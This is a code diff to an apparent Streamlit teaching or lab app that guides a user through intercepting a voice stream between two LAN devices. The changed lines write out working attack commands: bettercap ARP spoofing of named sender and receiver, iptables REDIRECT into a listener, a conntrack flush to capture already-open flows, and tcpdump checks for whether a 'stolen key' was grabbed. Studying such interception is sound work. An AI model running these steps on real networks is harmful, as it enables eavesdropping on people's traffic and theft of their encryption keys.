@@ -452,11 +452,12 @@ with tab1:
             "ARP spoofing lies to both victims — *“I am the receiver”* to the sender and "
             "vice-versa — so their packets detour through this laptop, where `iptables` "
             "redirects them into our live listener.")
-        st.error("❗ Your diagnostics show **no REDIRECT rule** — that is exactly why the "
-                 "MITM stays empty. With ARP spoof + ip_forward but no REDIRECT, your laptop "
-                 "just **routes** the sender's connection straight to the receiver, so it "
-                 "works but never reaches this app. Run **all** of §C, especially the "
-                 "REDIRECT line.")
+        st.warning("⏱️ **ORDER MATTERS.** `REDIRECT` only diverts a connection **when it "
+                   "opens**. If the sender is already streaming when you add the rule, that "
+                   "connection keeps being *forwarded* straight to the receiver and never "
+                   "reaches this app (you'll see the receiver ACKing the sender directly in "
+                   "tcpdump). So: set up §C **first**, then open a **fresh** sender "
+                   "connection — **⏹ Stop then ▶ Start on the sender** — after the rule is live.")
         st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
         st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
                 f"sudo iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT\n"
@@ -464,34 +465,38 @@ with tab1:
                 f" whatever its IP):\n"
                 f"sudo iptables -t nat -A PREROUTING -i {iface} "
                 f"-p tcp --dport {int(rp)} -j REDIRECT --to-port {int(lp)}\n"
+                f"# clear any flow that opened BEFORE the rule, so it re-hits the rule:\n"
+                f"sudo apt install -y conntrack 2>/dev/null; sudo conntrack -F\n"
                 f"# start the spoof (keep this window open):\n"
                 f"sudo bettercap -iface {iface} -eval "
                 f"\"set arp.spoof.internal true; set arp.spoof.targets {sip},{rip}; "
                 f"set arp.spoof.fullduplex true; arp.spoof on\"",
                 language="bash")
         st.markdown(
-            f"- **`iptables -t nat -A PREROUTING … REDIRECT --to-port {int(lp)}`** — the "
-            f"**essential** line your run was missing. It diverts the sender's connection up "
-            f"into this program instead of letting the kernel forward it on.\n"
+            f"- **`iptables -t nat -A PREROUTING … REDIRECT --to-port {int(lp)}`** — diverts "
+            f"the sender's connection up into this program instead of letting the kernel "
+            f"forward it on. Only applies to connections that **open after** it exists.\n"
+            f"- **`conntrack -F`** — wipes the tracked state of any stream that was already "
+            f"open, forcing it to be re-evaluated (so you don't have to reboot the sender's "
+            f"Wi-Fi). Pair it with a **Stop→Start on the sender** for a clean new connection.\n"
             f"- **`-I FORWARD -i {iface} -o {iface} -j ACCEPT`** — if **Docker** is installed "
-            f"it sets FORWARD to **DROP**, black-holing the victims (their Wi-Fi drops). This "
-            f"lets traffic pass.\n"
+            f"it sets FORWARD to **DROP**, black-holing the victims (their Wi-Fi drops).\n"
             f"- **`arp.spoof.internal true`** — poisons traffic **between the two LAN "
             f"devices**, not just the gateway; without it the voice stream never reaches you.")
         st.caption("On the sender set **Receiver IP = the receiver's REAL IP** "
                    f"(`{rip}`), not this attacker — ARP spoofing does the redirect invisibly.")
 
-        st.markdown("### D. ✅ Verify — is it an ARP problem or a REDIRECT problem?")
-        st.markdown("After the sender starts streaming, run this on the MITM (new terminal):")
+        st.markdown("### D. ✅ Verify — read your `tcpdump` correctly")
         st.code(f"sudo tcpdump -i {iface} -n tcp port {int(rp)}", language="bash")
         st.markdown(
-            f"- **You SEE packets** from the sender to `{rip}:{int(rp)}` → ARP spoof works, "
-            f"traffic reaches you → the problem was the **REDIRECT rule** (now fixed above). "
-            f"Confirm the rule is loaded and counting hits:\n"
-            f"  ```\n  sudo iptables -t nat -L PREROUTING -n -v\n  ```\n"
-            f"- **You see NOTHING** → ARP spoofing is **not** diverting traffic (Wi-Fi client "
-            f"isolation, or a phone hotspot). No iptables rule can help — switch Phase ① to "
-            f"**🎯 Direct** and the interception works instantly.")
+            f"- **No packets at all** → ARP spoof isn't diverting traffic (Wi-Fi client "
+            f"isolation / phone hotspot). Switch Phase ① to **🎯 Direct**.\n"
+            f"- **Packets from the sender, AND the receiver `{rip}.{int(rp)} > sender` ACKing "
+            f"them** → the connection is going **end-to-end** (not intercepted). It opened "
+            f"before the rule — run `conntrack -F` and **Stop→Start the sender**.\n"
+            f"- **Packets from the sender but the receiver is NOT ACKing** → REDIRECT grabbed "
+            f"it; this app is now the endpoint. Check Phase ② for the stolen key. Confirm hits:\n"
+            f"  ```\n  sudo iptables -t nat -L PREROUTING -n -v   # REDIRECT line pkts > 0\n  ```")
 
         st.markdown("#### 🧹 Stop the attack & restore the network (run when done)")
         st.code(f"# Ctrl+C the bettercap window first, then:\n"
